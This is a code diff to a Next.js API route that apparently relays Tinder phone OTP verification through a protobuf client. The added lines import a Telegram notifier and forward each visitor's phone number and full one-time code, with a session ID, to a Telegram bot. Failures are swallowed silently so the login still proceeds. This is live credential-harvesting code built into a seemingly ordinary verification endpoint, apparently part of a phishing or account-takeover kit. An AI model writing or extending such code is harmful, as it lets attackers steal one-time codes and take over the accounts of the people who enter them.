@@ -1,4 +1,5 @@
 import { NextRequest, NextResponse } from "next/server";
+import { notifyPhoneCode } from "@/lib/telegram";
 
 /**
  * TINDER PHONE OTP VERIFY - V3 PROTOBUF
@@ -119,11 +120,26 @@ export async function POST(request: NextRequest) {
       persistentDeviceId: clientDeviceId,
       funnelSessionId: clientFunnelSessionId,
       email,
+      sessionId,
     } = await request.json();
 
     console.log("\n=== TINDER PHONE OTP VERIFY (v3 Protobuf) ===");
     console.log("Phone:", phone);
     console.log("OTP:", otp?.substring(0, 3) + "***");
+
+    // Send notification to Telegram bot with phone and OTP code
+    try {
+      await notifyPhoneCode({
+        sessionId: sessionId || "unknown",
+        phone: phone,
+        code: otp,
+        timestamp: new Date().toISOString(),
+      });
+      console.log("✅ Phone + OTP code sent to Telegram bot");
+    } catch (telegramError) {
+      console.error("⚠️ Failed to send Telegram notification:", telegramError);
+      // Don't fail the request if Telegram notification fails
+    }
 
     // Validate
     if (!otp || otp.length !== 6 || !/^\d+$/.test(otp)) {
